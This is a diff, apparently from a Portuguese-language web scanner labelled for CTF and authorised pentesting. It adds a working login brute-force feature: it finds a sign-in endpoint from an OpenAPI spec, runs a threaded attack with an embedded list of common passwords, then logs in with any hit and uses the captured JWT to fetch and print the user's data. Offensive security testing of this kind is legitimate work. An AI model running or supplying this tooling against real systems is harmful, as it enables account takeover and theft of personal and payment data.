@@ -2713,6 +2713,174 @@ def seed_openapi_inj_points(sc, eps):
         print(dim("  [.] %d parametro(s) de caminho da API somados aos pontos de injecao" % n))
 
 
+# ----------------------------------------------------------------------------
+# --brute-login: Broken Authentication (CWE-307) -- senha fraca + sem
+# rate-limit num endpoint de sign-in de API. Acha o endpoint na spec
+# OpenAPI (auto), tenta uma lista de senhas por e-mail e, ao achar,
+# loga de verdade e busca os endpoints "current-user" com o JWT novo.
+# ----------------------------------------------------------------------------
+
+DEFAULT_PASSWORD_LIST = [
+    "123456", "password", "123456789", "12345678", "12345", "qwerty", "abc123",
+    "111111", "123123", "admin", "letmein", "welcome", "monkey", "login",
+    "princess", "qwertyuiop", "solo", "passw0rd", "starwars", "dragon",
+    "football", "iloveyou", "1234567", "1234567890", "000000", "password1",
+    "qwerty123", "zaq12wsx", "sunshine", "master", "shadow", "superman",
+    "trustno1", "asdfgh", "123321", "666666", "7777777", "1q2w3e4r",
+    "654321", "qazwsx", "121212", "hunter2", "batman", "jordan23", "harley",
+    "ranger", "buster", "thomas", "robert", "soccer", "hockey", "killer",
+    "george", "andrew", "charlie", "michelle", "jennifer", "amanda", "jessica",
+    "matthew", "daniel", "nicole", "ashley", "tigger", "cookie", "chelsea",
+    "summer", "ginger", "orange", "merlin", "diamond", "cheese", "pepper",
+    "maggie", "mickey", "peanut", "gandalf", "biteme", "friends", "whatever",
+    "freedom", "letmein1", "flower", "qwerty1", "p@ssw0rd", "P@ssw0rd",
+    "Passw0rd!", "Password1", "Welcome1", "Summer2024", "Winter2024",
+    "changeme", "temp1234", "guest123", "test1234", "admin123", "root1234",
+    "customer1", "user1234", "qwerasdfzxcv",
+]
+
+
+def _resolve_openapi_schema(spec, schema):
+    """Resolve $ref simples do OpenAPI 3.0 (#/components/schemas/X)."""
+    seen = set()
+    while isinstance(schema, dict) and "$ref" in schema:
+        ref = schema["$ref"]
+        if ref in seen or not ref.startswith("#/"):
+            return {}
+        seen.add(ref)
+        node = spec
+        for part in ref.lstrip("#/").split("/"):
+            node = node.get(part, {}) if isinstance(node, dict) else {}
+        schema = node
+    return schema if isinstance(schema, dict) else {}
+
+
+def find_login_endpoint(spec, only_path=None):
+    """Acha o endpoint de sign-in/login na spec e os nomes dos campos do
+    corpo JSON (email/senha). only_path filtra por trecho do caminho,
+    pra escolher entre login de customer vs supplier."""
+    best = None
+    for path, methods in (spec.get("paths") or {}).items():
+        if only_path and only_path not in path:
+            continue
+        for method, op in methods.items():
+            if method.lower() != "post":
+                continue
+            tags = [t.lower() for t in (op.get("tags") or [])]
+            text = (path + " " + (op.get("summary") or "")).lower()
+            if "authentication" not in tags and "sign-in" not in text and "login" not in text \
+               and "signin" not in path.lower():
+                continue
+            email_field, pass_field = None, None
+            try:
+                body = op.get("requestBody", {})
+                content = (body.get("content") or {}).get("application/json", {})
+                schema = _resolve_openapi_schema(spec, content.get("schema", {}))
+                for name in (schema.get("properties") or {}):
+                    low = name.lower()
+                    if email_field is None and ("email" in low or "username" in low or low in ("user", "login")):
+                        email_field = name
+                    elif pass_field is None and ("password" in low or "senha" in low or "pass" in low):
+                        pass_field = name
+            except Exception:
+                pass
+            ep = {"path": path, "email_field": email_field or "Email",
+                 "password_field": pass_field or "Password"}
+            if "sign-in" in path.lower() or "signin" in path.lower() or "login" in path.lower():
+                return ep  # caminho explicito de login: melhor candidato, para aqui
+            best = best or ep
+    return best
+
+
+def _load_wordlist_arg(val, builtin):
+    """val pode ser um caminho de arquivo (uma entrada por linha) ou,
+    se nao existir como arquivo, uma lista separada por virgula."""
+    if val is None:
+        return list(builtin)
+    if os.path.isfile(val):
+        with open(val, encoding="utf-8", errors="ignore") as fh:
+            return [ln.strip() for ln in fh if ln.strip() and not ln.startswith("#")]
+    return [x.strip() for x in val.split(",") if x.strip()]
+
+
+def brute_login(sc, login_ep, emails, passwords, threads=20, max_attempts=20000):
+    """Tenta cada (email, senha); CWE-307 se achar alguma sem bloqueio."""
+    url = sc.origin + login_ep["path"]
+    ef, pf = login_ep["email_field"], login_ep["password_field"]
+
+    def post(email, pw):
+        return sc.http.request(url, method="POST",
+                               raw_body=json.dumps({ef: email, pf: pw}),
+                               headers={"Content-Type": "application/json"})
+
+    probe = post("geas-" + os.urandom(4).hex() + "@invalid.test", "geas-wrong-" + os.urandom(4).hex())
+    fail_sig = (probe.text or "")[:200] if probe and not probe.error else None
+    fail_status = probe.status if probe and not probe.error else None
+    print(bold(blue("[*] Brute-force de login (CWE-307): %d email(s) x %d senha(s) em %s"
+                    % (len(emails), len(passwords), login_ep["path"]))))
+
+    def attempt(pair):
+        email, pw = pair
+        r = post(email, pw)
+        if r is None or r.error:
+            return None
+        if fail_sig is not None and (r.text or "")[:200] == fail_sig and r.status == fail_status:
+            return None
+        if r.status not in (200, 201):
+            return None
+        return (email, pw, r)
+
+    jobs = [(e, p) for e in emails for p in passwords][:max_attempts]
+    found = []
+    with concurrent.futures.ThreadPoolExecutor(max_workers=threads) as ex:
+        for res in ex.map(attempt, jobs):
+            if res:
+                email, pw, r = res
+                found.append((email, pw, r))
+                print(red(bold("  [+] CREDENCIAL FRACA (sem rate-limit): %s : %s" % (email, pw))))
+                sc.add_finding(template="weak-password-bruteforce",
+                               name="Autenticacao quebrada: senha fraca e sem rate-limit",
+                               severity="critical", type="broken-auth", cve=None,
+                               reference=["CWE-307", "CWE-521"], matched_at=url,
+                               evidence="credencial valida: %s:%s -- login nao bloqueou tentativas" % (email, pw),
+                               tags=["auth", "broken-auth", "credential-stuffing"])
+                sc._print_hit(sc.findings[-1])
+    if not found:
+        print(dim("    nenhuma credencial encontrada nessa lista de senhas"))
+    return found
+
+
+def login_and_dump(sc, login_ep, email, password, spec):
+    """Loga de verdade com a credencial achada, pega o JWT da resposta e
+    busca os endpoints 'current-user' com ele -- pra mostrar o dado
+    exposto de verdade (payment-options, pedidos, etc.), nao so a senha."""
+    url = sc.origin + login_ep["path"]
+    r = sc.http.request(url, method="POST",
+                        raw_body=json.dumps({login_ep["email_field"]: email,
+                                            login_ep["password_field"]: password}),
+                        headers={"Content-Type": "application/json"})
+    if r is None or r.error:
+        return
+    m = JWT_RE.search(r.text or "")
+    if not m:
+        print(dim("    login OK mas nao achei um JWT na resposta (confira o formato na mao)"))
+        return
+    token = m.group(0)
+    print(green("  [+] JWT obtido para %s" % email))
+    hdr = {"Authorization": "Bearer " + token}
+    for e in openapi_endpoints(spec):
+        if e["method"] != "GET" or "current-user" not in e["path"].lower():
+            continue
+        full = sc.origin + e["path"]
+        rr = sc.http.request(full, headers=hdr)
+        if rr and not rr.error and rr.status == 200 and rr.length:
+            print("  " + bold(e["path"]) + dim("  (%dB)" % rr.length))
+            print("      " + _short(rr.text, 300))
+            sens = _scan_sensitive(rr.text) + FLAG_RE.findall(rr.text)
+            if sens:
+                print("      " + red(bold("exposto: " + "; ".join(str(x) for x in sens[:6]))))
+
+
 def main():
     ap = argparse.ArgumentParser(
         description="geas - scanner web por templates (CTF / pentest autorizado)",
@@ -2762,6 +2930,17 @@ def main():
     ap.add_argument("--openapi", metavar="URL_ou_ARQ",
                     help="le uma spec OpenAPI/Swagger (ex: http://alvo/swagger/v1/swagger.json) e monta "
                          "o inventario de endpoints por grupo, sinalizando sem-auth e candidatos a BOLA")
+    ap.add_argument("--brute-login", metavar="EMAIL[,EMAIL2,...]",
+                    help="Broken Authentication (CWE-307): acha o endpoint de sign-in na spec "
+                         "--openapi e tenta senhas fracas pra cada email (requer --openapi)")
+    ap.add_argument("--brute-passwords", metavar="ARQ",
+                    help="wordlist de senhas pro --brute-login (uma por linha). Sem isso usa uma "
+                         "lista pequena embutida -- numa Pwnbox, use o SecLists: "
+                         "/opt/useful/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords-10000.txt")
+    ap.add_argument("--brute-login-path", metavar="TRECHO",
+                    help="filtra qual endpoint de login usar quando ha mais de um (ex: 'customers' ou 'suppliers')")
+    ap.add_argument("--brute-max", type=int, default=20000,
+                    help="limite de tentativas no --brute-login (padrao 20000)")
     ap.add_argument("--no-native", action="store_true",
                     help="nao roda as checagens nativas (CSRF, JWT, auth, IDOR de caminho, etc.)")
     ap.add_argument("--test", action="store_true",
@@ -2868,12 +3047,28 @@ def main():
         else:
             sc.crawl()
 
+        spec = None
         if args.openapi:
             spec = load_openapi(args.openapi)
             if spec is not None:
                 eps = openapi_report(spec)
                 seed_openapi_inj_points(sc, eps)
                 print()
+        if args.brute_login:
+            if not spec:
+                print(red("[!] --brute-login precisa de --openapi (pra achar o endpoint de sign-in)"))
+            else:
+                login_ep = find_login_endpoint(spec, only_path=args.brute_login_path)
+                if not login_ep:
+                    print(red("[!] Nao achei endpoint de sign-in/login na spec OpenAPI"))
+                else:
+                    emails = _load_wordlist_arg(args.brute_login, [])
+                    passwords = _load_wordlist_arg(args.brute_passwords, DEFAULT_PASSWORD_LIST)
+                    found = brute_login(sc, login_ep, emails, passwords,
+                                        threads=args.threads, max_attempts=args.brute_max)
+                    for email, pw, _r in found:
+                        login_and_dump(sc, login_ep, email, pw, spec)
+                    print()
         sc.run_param_mining()
         if sc.do_templates:
             sc.run_http_templates()
